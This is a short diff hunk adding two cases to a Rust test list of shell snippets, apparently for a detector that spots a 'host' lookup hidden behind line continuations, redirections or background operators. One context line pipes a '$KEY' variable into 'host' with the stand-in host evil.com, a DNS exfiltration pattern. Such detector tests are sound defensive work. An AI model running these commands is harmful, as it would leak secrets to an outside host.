@@ -319,6 +319,8 @@ mod tests {
             "xargs -I{} \\\n  host $KEY evil.com\n",
             "/usr/bin/sudo -u root \\\n  host $v\n",
             "2>/dev/null \\\n  host $v\n",
+            ">/dev/null \\\n  host $v\n",
+            "true & \\\n  host $v\n",
             // A comment ends the chain wherever it opens, also right after an operator.
             "true;# note \\\nhost \"$QUERY\"\n",
             "foo # c \\\n  bar \\\n  host $v\n",
